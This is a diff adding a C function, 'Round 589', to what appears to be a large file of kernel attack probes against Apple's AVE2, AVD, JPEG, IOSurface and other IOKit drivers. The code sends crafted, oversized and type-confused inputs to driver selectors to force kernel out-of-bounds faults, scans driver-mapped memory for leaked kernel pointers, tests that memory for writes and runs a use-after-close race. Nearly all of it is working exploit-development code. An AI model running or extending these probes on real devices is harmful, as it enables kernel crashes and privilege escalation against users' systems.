@@ -45112,6 +45112,495 @@ void r588_cs_invalid_iosurface(void) {
 }
 
 /* ===================================================================
+ * Round 589: AVE Driver Kernel Fault Probe
+ *
+ * Goal: trigger a reproducible kernel-side fault through the AppleAVE2
+ * IOKit user client. Strategy:
+ *   Phase 1 — Open every accessible IOKit driver, record connections
+ *   Phase 2 — For AVE2/AVD/JPEG drivers: send external methods with
+ *             crafted struct input (large buffers, bad magic, type-confused
+ *             pointers) to push past userspace validation into kernel code
+ *   Phase 3 — IOSurface + AVE2 combo: create a surface, pass its ID as
+ *             input to AVE2 selectors that expect IOSurface references,
+ *             with wrong-sized struct to trigger kernel OOB read/write
+ *   Phase 4 — MapMemory scan: map shared memory from every openable
+ *             driver and scan for kernel pointers leaked into mapped pages
+ *   Phase 5 — Race: rapidly open/close AVE connections while calling
+ *             external methods on them from another thread (use-after-close)
+ * =================================================================== */
+#include <signal.h>
+#include <setjmp.h>
+
+static volatile sig_atomic_t s_r589_sig = 0;
+static sigjmp_buf s_r589_jmp;
+
+static void r589_sig_handler(int sig) {
+    s_r589_sig = sig;
+    siglongjmp(s_r589_jmp, 1);
+}
+
+/* Race thread context */
+struct r589_race_ctx {
+    volatile int running;
+    volatile io_connect_t conn;
+    volatile int race_hits;
+    volatile int race_errors;
+};
+
+static void *r589_race_closer(void *arg) {
+    struct r589_race_ctx *rc = (struct r589_race_ctx *)arg;
+    while (rc->running) {
+        if (rc->conn) {
+            IOServiceClose(rc->conn);
+            rc->conn = 0;
+            rc->race_hits++;
+        }
+        usleep(50 + (arc4random_uniform(200)));
+    }
+    return NULL;
+}
+
+void r589_ave_kernel_fault(void) {
+    rlog("=== Round 589: AVE Driver Kernel Fault Probe ===\n\n");
+    if (g_log) fflush(g_log);
+
+    struct sigaction sa, sa_old_bus, sa_old_segv;
+    memset(&sa, 0, sizeof(sa));
+    sa.sa_handler = r589_sig_handler;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = 0;
+    sigaction(SIGBUS, &sa, &sa_old_bus);
+    sigaction(SIGSEGV, &sa, &sa_old_segv);
+
+    /* ---- Phase 1: Enumerate all openable IOKit drivers ---- */
+    rlog("--- Phase 1: IOKit driver enumeration ---\n");
+
+    const char *target_drivers[] = {
+        "AppleAVE2Driver", "AppleAVE2UserClient",
+        "AppleAVD", "AppleAVDUserClient",
+        "AppleJPEGDriver", "AppleJPEGDriverUserClient",
+        "IOSurfaceRoot",
+        "AGXAccelerator", "AGXFamilyAccelerator",
+        "AppleH13CamIn", "AppleSPU",
+        "IOHIDSystem",
+        NULL
+    };
+
+    typedef struct {
+        const char *name;
+        io_connect_t conn;
+        uint32_t uctype;
+    } opened_driver_t;
+
+    opened_driver_t opened[64];
+    int n_opened = 0;
+
+    for (int i = 0; target_drivers[i]; i++) {
+        io_service_t svc = IOServiceGetMatchingService(kIOMasterPortDefault,
+            IOServiceMatching(target_drivers[i]));
+        if (!svc) continue;
+
+        for (uint32_t uctype = 0; uctype <= 5; uctype++) {
+            io_connect_t conn = 0;
+            kern_return_t kr = IOServiceOpen(svc, mach_task_self(), uctype, &conn);
+            if (kr == 0 && conn && n_opened < 64) {
+                rlog("  OPENED: %s type=%u conn=0x%x\n", target_drivers[i], uctype, conn);
+                opened[n_opened].name = target_drivers[i];
+                opened[n_opened].conn = conn;
+                opened[n_opened].uctype = uctype;
+                n_opened++;
+            }
+        }
+        IOObjectRelease(svc);
+    }
+    rlog("  Total opened: %d drivers\n\n", n_opened);
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 2: Crafted external method calls ---- */
+    rlog("--- Phase 2: Crafted external method fuzzing ---\n");
+
+    for (int d = 0; d < n_opened; d++) {
+        rlog("\n  Driver: %s (conn=0x%x type=%u)\n", opened[d].name, opened[d].conn, opened[d].uctype);
+
+        /* 2a: Selector sweep with oversized struct input */
+        uint8_t big_input[4096];
+        memset(big_input, 0x41, sizeof(big_input));
+        /* Plant IOSurface-like magic in the buffer */
+        *(uint32_t *)(big_input + 0) = 0x494F5346; /* 'IOSF' */
+        *(uint32_t *)(big_input + 4) = 0x00001000; /* size=4096 */
+        *(uint64_t *)(big_input + 8) = 0xDEADBEEFCAFEBABEULL; /* fake ptr */
+        /* Plant values that look like IOSurface IDs */
+        *(uint32_t *)(big_input + 16) = 1; /* surface ID 1 */
+        *(uint32_t *)(big_input + 20) = 7; /* surface ID 7 (from R587) */
+
+        uint8_t struct_out[4096];
+        uint64_t scalar_out[16];
+
+        for (int sel = 0; sel < 32; sel++) {
+            s_r589_sig = 0;
+            if (sigsetjmp(s_r589_jmp, 1) != 0) {
+                rlog("    *** SIGNAL %d on sel %d! Kernel-side fault? ***\n",
+                     s_r589_sig, sel);
+                if (g_log) fflush(g_log);
+                continue;
+            }
+
+            /* Try with struct input (most likely to reach kernel parsing) */
+            memset(struct_out, 0, sizeof(struct_out));
+            memset(scalar_out, 0, sizeof(scalar_out));
+            uint32_t out_cnt = 16;
+            size_t struct_out_sz = sizeof(struct_out);
+
+            kern_return_t kr = IOConnectCallMethod(opened[d].conn, sel,
+                NULL, 0, big_input, sizeof(big_input),
+                scalar_out, &out_cnt, struct_out, &struct_out_sz);
+
+            if (kr == 0) {
+                rlog("    sel %d: SUCCESS out_cnt=%u struct_out_sz=%zu\n",
+                     sel, out_cnt, struct_out_sz);
+                /* Scan for kernel pointers in output */
+                for (uint32_t j = 0; j < out_cnt; j++) {
+                    if ((scalar_out[j] >> 40) == 0xFFFFFF) {
+                        rlog("      *** KPTR scalar[%u] = 0x%016llx ***\n",
+                             j, (unsigned long long)scalar_out[j]);
+                    }
+                }
+                for (size_t j = 0; j + 8 <= struct_out_sz; j += 8) {
+                    uint64_t v;
+                    memcpy(&v, struct_out + j, 8);
+                    if ((v >> 40) == 0xFFFFFF) {
+                        rlog("      *** KPTR struct+%zu = 0x%016llx ***\n",
+                             j, (unsigned long long)v);
+                    }
+                }
+                if (g_log) fflush(g_log);
+            } else if (kr != -536870206 && kr != -536870201 && kr != -536870211) {
+                /* Not BadArgument/Unsupported/NoPermission — interesting */
+                rlog("    sel %d: kr=0x%x (%d)\n", sel, kr, kr);
+            }
+
+            /* Also try with scalar inputs that look like surface IDs */
+            uint64_t scalar_in[4] = {7, 1, 0x1000, 0};
+            out_cnt = 16;
+            struct_out_sz = sizeof(struct_out);
+            memset(struct_out, 0, sizeof(struct_out));
+            memset(scalar_out, 0, sizeof(scalar_out));
+
+            kr = IOConnectCallMethod(opened[d].conn, sel,
+                scalar_in, 4, NULL, 0,
+                scalar_out, &out_cnt, struct_out, &struct_out_sz);
+
+            if (kr == 0 && (out_cnt > 0 || struct_out_sz > 0)) {
+                rlog("    sel %d (scalar): SUCCESS out_cnt=%u struct_out_sz=%zu\n",
+                     sel, out_cnt, struct_out_sz);
+                for (uint32_t j = 0; j < out_cnt; j++) {
+                    if ((scalar_out[j] >> 40) == 0xFFFFFF) {
+                        rlog("      *** KPTR scalar[%u] = 0x%016llx ***\n",
+                             j, (unsigned long long)scalar_out[j]);
+                    }
+                }
+                if (g_log) fflush(g_log);
+            }
+        }
+    }
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 3: IOSurface + AVE combo ---- */
+    rlog("\n--- Phase 3: IOSurface + AVE2 combined attack ---\n");
+    {
+        /* Create an IOSurface we control */
+        void *iosurface_create = dlsym(RTLD_DEFAULT, "IOSurfaceCreate");
+        void *iosurface_getid = dlsym(RTLD_DEFAULT, "IOSurfaceGetID");
+        void *iosurface_getba = dlsym(RTLD_DEFAULT, "IOSurfaceGetBaseAddress");
+        void *iosurface_lock = dlsym(RTLD_DEFAULT, "IOSurfaceLock");
+        void *iosurface_unlock = dlsym(RTLD_DEFAULT, "IOSurfaceUnlock");
+
+        typedef void* (*iosurface_create_t)(CFDictionaryRef);
+        typedef uint32_t (*iosurface_getid_t)(void*);
+        typedef void* (*iosurface_getba_t)(void*);
+        typedef int (*iosurface_lock_t)(void*, uint32_t, uint32_t*);
+        typedef int (*iosurface_unlock_t)(void*, uint32_t, uint32_t*);
+
+        if (iosurface_create && iosurface_getid) {
+            /* Create a 256-byte surface */
+            int w = 64, h = 64, bpr = 256, bpe = 4;
+            int alloc = bpr * h;
+            CFStringRef keys[] = {
+                CFSTR("IOSurfaceAllocSize"),
+                CFSTR("IOSurfaceWidth"),
+                CFSTR("IOSurfaceHeight"),
+                CFSTR("IOSurfaceBytesPerElement"),
+                CFSTR("IOSurfaceBytesPerRow"),
+                CFSTR("IOSurfacePixelFormat")
+            };
+            int vals_raw[] = { alloc, w, h, bpe, bpr, 0x42475241 };
+            CFNumberRef vals[6];
+            for (int i = 0; i < 6; i++)
+                vals[i] = CFNumberCreate(NULL, kCFNumberIntType, &vals_raw[i]);
+            CFDictionaryRef props = CFDictionaryCreate(NULL,
+                (const void **)keys, (const void **)vals, 6,
+                &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+            for (int i = 0; i < 6; i++) CFRelease(vals[i]);
+
+            void *surf = ((iosurface_create_t)iosurface_create)(props);
+            CFRelease(props);
+
+            if (surf) {
+                uint32_t sid = ((iosurface_getid_t)iosurface_getid)(surf);
+                rlog("  IOSurface created: ID=%u surf=%p\n", sid, surf);
+
+                /* Lock and fill with sentinel */
+                ((iosurface_lock_t)iosurface_lock)(surf, 0, NULL);
+                void *base = ((iosurface_getba_t)iosurface_getba)(surf);
+                if (base) {
+                    memset(base, 0xCC, alloc);
+                    rlog("  Base address: %p, filled with 0xCC\n", base);
+                }
+                ((iosurface_unlock_t)iosurface_unlock)(surf, 0, NULL);
+
+                /* Now pass this surface ID to every opened AVE-related driver */
+                for (int d = 0; d < n_opened; d++) {
+                    if (strstr(opened[d].name, "AVE") == NULL &&
+                        strstr(opened[d].name, "AVD") == NULL &&
+                        strstr(opened[d].name, "JPEG") == NULL)
+                        continue;
+
+                    rlog("  Combo: %s + IOSurface ID=%u\n", opened[d].name, sid);
+
+                    /* Build struct input with surface ID embedded at various offsets */
+                    uint8_t combo_buf[2048];
+                    memset(combo_buf, 0, sizeof(combo_buf));
+
+                    /* AVE2 expects: surface_id at offset 0, then codec params */
+                    *(uint32_t *)(combo_buf + 0) = sid;
+                    *(uint32_t *)(combo_buf + 4) = 1920;  /* width */
+                    *(uint32_t *)(combo_buf + 8) = 1080;  /* height */
+                    *(uint32_t *)(combo_buf + 12) = 0;    /* codec type */
+                    *(uint32_t *)(combo_buf + 16) = alloc; /* buffer size */
+                    /* Also stuff surface ID at other likely offsets */
+                    *(uint32_t *)(combo_buf + 64) = sid;
+                    *(uint32_t *)(combo_buf + 128) = sid;
+                    *(uint32_t *)(combo_buf + 256) = sid;
+
+                    /* Try selectors 0-20 with this combo buffer */
+                    for (int sel = 0; sel < 20; sel++) {
+                        s_r589_sig = 0;
+                        if (sigsetjmp(s_r589_jmp, 1) != 0) {
+                            rlog("    *** COMBO SIGNAL %d on %s sel %d! ***\n",
+                                 s_r589_sig, opened[d].name, sel);
+                            if (g_log) fflush(g_log);
+                            continue;
+                        }
+
+                        uint8_t out_buf[2048];
+                        uint64_t sout[8];
+                        uint32_t sout_cnt = 8;
+                        size_t out_buf_sz = sizeof(out_buf);
+                        memset(out_buf, 0, sizeof(out_buf));
+                        memset(sout, 0, sizeof(sout));
+
+                        /* Try different input sizes to hit different code paths */
+                        size_t sizes[] = {32, 64, 128, 256, 512, 1024, 2048};
+                        for (int si = 0; si < 7; si++) {
+                            kern_return_t kr = IOConnectCallMethod(opened[d].conn, sel,
+                                NULL, 0, combo_buf, sizes[si],
+                                sout, &sout_cnt, out_buf, &out_buf_sz);
+
+                            if (kr == 0) {
+                                rlog("    sel %d sz=%zu: SUCCESS sout_cnt=%u out_sz=%zu\n",
+                                     sel, sizes[si], sout_cnt, out_buf_sz);
+                                /* Check if surface backing was modified */
+                                ((iosurface_lock_t)iosurface_lock)(surf, 1, NULL);
+                                uint8_t *bp = (uint8_t *)((iosurface_getba_t)iosurface_getba)(surf);
+                                if (bp) {
+                                    int corrupted = 0;
+                                    for (int j = 0; j < alloc; j++) {
+                                        if (bp[j] != 0xCC) { corrupted++; }
+                                    }
+                                    if (corrupted > 0)
+                                        rlog("      *** SURFACE CORRUPTED: %d bytes changed! ***\n", corrupted);
+                                }
+                                ((iosurface_unlock_t)iosurface_unlock)(surf, 1, NULL);
+                                /* Check output for kernel pointers */
+                                for (uint32_t j = 0; j < sout_cnt; j++) {
+                                    if ((sout[j] >> 40) == 0xFFFFFF)
+                                        rlog("      *** KPTR sout[%u]=0x%016llx ***\n",
+                                             j, (unsigned long long)sout[j]);
+                                }
+                                for (size_t j = 0; j + 8 <= out_buf_sz; j += 8) {
+                                    uint64_t v;
+                                    memcpy(&v, out_buf + j, 8);
+                                    if ((v >> 40) == 0xFFFFFF)
+                                        rlog("      *** KPTR out+%zu=0x%016llx ***\n",
+                                             j, (unsigned long long)v);
+                                }
+                                if (g_log) fflush(g_log);
+                                break; /* found working size, stop */
+                            } else if (kr != -536870206 && kr != -536870201 && kr != -536870211) {
+                                rlog("    sel %d sz=%zu: kr=0x%x\n", sel, sizes[si], kr);
+                            }
+                        }
+                    }
+                }
+
+                /* Release surface */
+                CFRelease((CFTypeRef)surf);
+            } else {
+                rlog("  IOSurfaceCreate failed\n");
+            }
+        } else {
+            rlog("  IOSurface symbols not found\n");
+        }
+    }
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 4: MapMemory deep scan ---- */
+    rlog("\n--- Phase 4: MapMemory kernel pointer scan ---\n");
+    for (int d = 0; d < n_opened; d++) {
+        for (uint32_t mtype = 0; mtype < 8; mtype++) {
+            s_r589_sig = 0;
+            if (sigsetjmp(s_r589_jmp, 1) != 0) {
+                rlog("  MapMemory(%s, %u): SIGNAL %d\n",
+                     opened[d].name, mtype, s_r589_sig);
+                continue;
+            }
+
+            mach_vm_address_t addr = 0;
+            mach_vm_size_t size = 0;
+            kern_return_t kr = IOConnectMapMemory64(opened[d].conn, mtype,
+                mach_task_self(), &addr, &size, kIOMapAnywhere);
+            if (kr == 0 && size > 0) {
+                rlog("  MAP: %s type=%u addr=0x%llx sz=0x%llx\n",
+                     opened[d].name, mtype,
+                     (unsigned long long)addr, (unsigned long long)size);
+
+                /* Scan for kernel pointers */
+                int kptr_count = 0;
+                uint64_t *p = (uint64_t *)addr;
+                size_t nwords = size / 8;
+                if (nwords > 65536) nwords = 65536;
+                for (size_t j = 0; j < nwords; j++) {
+                    if ((p[j] >> 40) == 0xFFFFFF) {
+                        if (kptr_count < 10)
+                            rlog("    KPTR +0x%zx: 0x%016llx\n",
+                                 j * 8, (unsigned long long)p[j]);
+                        kptr_count++;
+                    }
+                }
+                if (kptr_count > 0)
+                    rlog("    *** %d kernel pointers found! ***\n", kptr_count);
+
+                /* Check if we can WRITE to mapped memory */
+                uint64_t saved = p[0];
+                p[0] = 0x4141414141414141ULL;
+                __asm__ volatile("dmb sy" ::: "memory");
+                if (p[0] == 0x4141414141414141ULL) {
+                    rlog("    *** WRITABLE mapped memory! ***\n");
+                    p[0] = saved; /* restore */
+                }
+
+                IOConnectUnmapMemory64(opened[d].conn, mtype,
+                    mach_task_self(), addr);
+                if (g_log) fflush(g_log);
+            }
+        }
+    }
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 5: Use-after-close race ---- */
+    rlog("\n--- Phase 5: IOKit use-after-close race ---\n");
+    {
+        /* Target: AVE2 or any driver we could open */
+        const char *race_target = NULL;
+        for (int d = 0; d < n_opened; d++) {
+            if (strstr(opened[d].name, "AVE") || strstr(opened[d].name, "JPEG")) {
+                race_target = opened[d].name;
+                break;
+            }
+        }
+        if (!race_target && n_opened > 0)
+            race_target = opened[0].name;
+
+        if (race_target) {
+            rlog("  Race target: %s\n", race_target);
+            struct r589_race_ctx rc = {0};
+            rc.running = 1;
+
+            io_service_t svc = IOServiceGetMatchingService(kIOMasterPortDefault,
+                IOServiceMatching(race_target));
+
+            if (svc) {
+                pthread_t closer_thread;
+                pthread_create(&closer_thread, NULL, r589_race_closer, &rc);
+
+                int race_attempts = 0;
+                int race_successes = 0;
+                int race_uaf_signals = 0;
+
+                for (int attempt = 0; attempt < 200; attempt++) {
+                    race_attempts++;
+
+                    /* Open a connection */
+                    io_connect_t conn = 0;
+                    kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 0, &conn);
+                    if (kr != 0 || !conn) continue;
+                    race_successes++;
+
+                    rc.conn = conn;
+
+                    /* Immediately try to use it — race with closer */
+                    s_r589_sig = 0;
+                    if (sigsetjmp(s_r589_jmp, 1) != 0) {
+                        race_uaf_signals++;
+                        rlog("    UAF SIGNAL %d on attempt %d!\n", s_r589_sig, attempt);
+                        if (g_log) fflush(g_log);
+                        continue;
+                    }
+
+                    uint64_t out[8] = {0};
+                    uint32_t out_cnt = 8;
+                    for (int sel = 0; sel < 5; sel++) {
+                        IOConnectCallMethod(conn, sel, NULL, 0, NULL, 0,
+                            out, &out_cnt, NULL, NULL);
+                    }
+
+                    /* If closer hasn't closed it yet, we do */
+                    if (rc.conn) {
+                        rc.conn = 0;
+                        IOServiceClose(conn);
+                    }
+
+                    usleep(10);
+                }
+
+                rc.running = 0;
+                pthread_join(closer_thread, NULL);
+
+                IOObjectRelease(svc);
+                rlog("  Race results: %d attempts, %d opens, %d closes, %d UAF signals\n",
+                     race_attempts, race_successes, rc.race_hits, race_uaf_signals);
+            } else {
+                rlog("  Could not find service for race target\n");
+            }
+        } else {
+            rlog("  No drivers available for race\n");
+        }
+    }
+    if (g_log) fflush(g_log);
+
+    /* Cleanup */
+    for (int d = 0; d < n_opened; d++) {
+        IOServiceClose(opened[d].conn);
+    }
+
+    sigaction(SIGBUS, &sa_old_bus, NULL);
+    sigaction(SIGSEGV, &sa_old_segv, NULL);
+
+    rlog("\n=== Round 589 complete ===\n");
+    if (g_log) fflush(g_log);
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
